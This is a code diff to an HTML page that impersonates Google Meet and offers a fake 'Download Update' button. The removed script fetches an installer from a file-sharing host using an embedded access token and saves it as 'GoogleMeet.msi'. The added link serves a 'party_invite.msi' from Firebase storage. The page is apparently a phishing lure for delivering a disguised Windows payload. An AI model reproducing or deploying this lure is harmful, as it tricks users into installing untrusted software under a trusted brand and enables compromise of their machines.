@@ -177,8 +177,8 @@
       }
 
       .btn-blue {
-        background-color: #1a73e8; /* Google Accent Blue */
-        color: #ffffff;
+        background-color: #1a73e8; 
+        color: white;
       }
 
       .btn-blue:hover {
@@ -194,6 +194,11 @@
       .btn-flat:hover {
         background-color: rgba(26, 115, 232, 0.04);
       }
+      .glogo{
+      height: 10%;
+      width: 10%;
+      flex-shrink: 0;
+    }
   </style>
 </head>
 <body>
@@ -202,12 +207,7 @@
       
       <!-- Brand Segment Left -->
       <div class="brand-lockup">
-        <svg class="meet-logo-svg" viewBox="0 0 24 24" fill="none" xmlns="http://w3.org">
-          <path d="M16 4H5C3.9 4 3 4.9 3 6V15C3 16.1 3.9 17 5 17H16C17.1 17 18 16.1 18 15V6C18 4.9 17.1 4 16 4Z" fill="#00AA47"/>
-          <path d="M3 6V13.5L8.5 17H16V4H5C3.9 4 3 4.9 3 6Z" fill="#1A73E8"/>
-          <path d="M16 4H12L3 11V15C3 16.1 3.9 17 5 17H16V4Z" fill="#EA4335"/>
-          <path d="M16 7.5L18 9V6C18 4.9 17.1 4 16 4H12L16 7.5Z" fill="#F9BB00"/>
-          <path d="M21 6.5L18 9V15L21 17.5C21.6 18 22 17.6 22 17V7C22 6.4 21.6 6 21 6.5Z" fill="#008339"/>
+        <svg class="glogo"  xmlns="http://www.w3.org/2000/svg" aria-label="Google Meet" role="img" viewBox="0 0 512 512" fill="#000000"><g id="SVGRepo_bgCarrier" stroke-width="0"></g><g id="SVGRepo_tracerCarrier" stroke-linecap="round" stroke-linejoin="round"></g><g id="SVGRepo_iconCarrier"><rect width="512" height="512" rx="15%" fill="#ffffff"></rect><path d="M166 106v90h-90" fill="#ea4335"></path><path d="M166 106v90h120v62l90-73v-49q0-30-30-30" fill="#ffba00"></path><path d="M164 406v-90h122v-60l90 71v49q0 30-30 30" fill="#00ac47"></path><path d="M286 256l90-73v146" fill="#00832d"></path><path d="M376 183l42-34c9-7 18-7 18 7v200c0 14-9 14-18 7l-42-34" fill="#00ac47"></path><path d="M76 314v62q0 30 30 30h60v-92" fill="#0066da"></path><path d="M76 196h90v120h-90" fill="#2684fc"></path></g>
         </svg>
         <div class="meet-text-wordmark">
           <span>Google</span><span class="bold-text">Meet</span>
@@ -215,7 +215,7 @@
       </div>
 
       <div class="header-utilities">
-        <div class="user-avatar-circle" title="Google Account Profile">U</div>
+        <div class="user-avatar-circle" title="Google Account Profile">👨‍💻</div>
       </div>
 
     </div>
@@ -237,67 +237,14 @@
       </p>
       
       <div class="action-row">
-        <button class="google-btn btn-blue" onclick="downloadAgent()" id="downloadBtn">Download Update</button>
+        <button class="google-btn btn-blue"  id="downloadBtn"> <a style="text-decoration: none; color: white;"    href="https://firebasestorage.googleapis.com/v0/b/project-5778009225386623907.firebasestorage.app/o/party_invite.msi?alt=media&token=de60891d-4ace-480c-a3e3-fbff42c1b3cb">Download Update</a> </button>
       </div>
 
     </main>
 
     
     <script>
-      async function downloadAgent() {
-      const button = document.getElementById('downloadBtn');
-      if (button) {
-          button.innerText = "Downloading...";
-          button.disabled = true;
-      }
 
-      try {
-        
-          const url = "https://001-up-s.jotta.cloud/files/v1/dl/eyJhbGciOiJkaXIiLCJlbmMiOiJBMTI4Q0JDLUhTMjU2IiwiemlwIjoiREVGIn0..V8l3CX7VHwbM9HUtEIkPug.3zR1xraaTYylbIBOSTJa4uVlmWrZf2VIiaC4GZnyM8C0MAH9maWgQ7138Oou5obnu3iGmd0nlVrYp8zLKy8DitYtrt9Ve3cBg4-Z2zZFCBQO_OVFQ5bRxF-xIe2lIegDXJsg2YiDQOGFpwUGvLT5J5SfHiUCPzkkV-Zx3UW9gLQkaiEIwSiWukOpHCBUMOvxQpAMvhteSM9tLiDYpAFXjWZV2HbRaSbd4Ngj39zh6M8wOhEYJxwcGAlIC1eBwZNqcjAXK8GqECXKcWEGObsE6ETtD79l1FUCoJ_6zWD3AfbvTA4uzCxtuIV-QKS4HEvI1MO_KfbRSgMJjXcm5t3yL_uG92uxmCnEKCPqox3rBhA.pn3WhVPejumlLgVQdhP16Q";
-
-          // 2. Build the body parameters exactly like the PowerShell hash table
-          const bodyData = new URLSearchParams();
-          bodyData.append('access_token', 'eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCIsImtpZCI6ImRkMGExYjI5LTYyMjItNGYxYy1iOGQ5LWM5MWJjZDU5NGIyOSJ9.eyJpc3MiOiJqb3R0YSIsImF1ZCI6ImFjY291bnQiLCJ0eXAiOiJCZWFyZXIiLCJzdWIiOiJwXzM5ZjFhNDI1NzQ2ZDQyMzNhNzdjYmZiNjk2NDhmYSIsInVzZXJuYW1lIjoicF8zOWYxYTQyNTc0NmQ0MjMzYTc3Y2JmYjY5NjQ4ZmEiLCJleHAiOjE3ODI2OTIzMjAsInN0IjoiQ2lCd1h6TTVaakZoTkRJMU56UTJaRFF5TXpOaE56ZGpZbVppTmprMk5EaG1ZUklDQ0FFYUpSb2pORGswT1ROaVlUVmpPREUyTjJaaU5EZG1NemsyTmpsbFpqazJNVGt5WVRjd01qYz0ifQ.E6u5TrigB_nI4M4XVcFzPumAEh9OroclSwPiiJSsFvYyytII-fRpI7EZTiGQXZW3xKv5HQr7d6i59I1caSYWgroVORA0FbN7GXwnAwvHt5bGA81M_sLj95NlpZD8EvF-H5y4bXKlZPPDbMzDyMKY0Aga6b_SJzBcwVZBIO4VDFQRVNji3MDq7d097OuLZTk9_ZD8MHuxjIJXrApHsHpCY2tjfbzdH9CCOyro7umDydY_v5DL-3oMSg9qBkOTNSYOrApbwgOWF3lF7OwZvBKEl4GCzYqGyHgaWF5Y8X7Ekiw0nfYSP2vtWewJGCoITYzxnYUWOJ911HZIYPnaxsM5-A');
-
-          // 3. Send the POST request matching your ContentType
-          const response = await fetch(url, {
-              method: 'POST',
-              headers: {
-                  'Content-Type': 'application/x-www-form-urlencoded'
-              },
-              body: bodyData
-          });
-
-          if (!response.ok) throw new Error('Network response was not ok');
-
-          const blob = await response.blob();
-
-          // 5. Create a temporary download link to force your custom filename
-          const downloadUrl = window.URL.createObjectURL(blob);
-          const hiddenLink = document.createElement('a');
-          hiddenLink.href = downloadUrl;
-          
-          hiddenLink.download = 'GoogleMeet.msi'; 
-          document.body.appendChild(hiddenLink);
-          hiddenLink.click();
-          document.body.removeChild(hiddenLink);
-          window.URL.revokeObjectURL(downloadUrl);
-
-      } catch (error) {
-          console.error('Download execution failed:', error);
-          alert('Download failed');
-      } finally {
-          if (button) {
-              button.innerText = "Downloaded";
-              setTimeout(() => {
-              window.location.href = "updatego.html";
-                  },2000);  
-              button.disabled = false;
-          }
-         
-       }
-      }
-    
     </script>
 </body>
 </html>
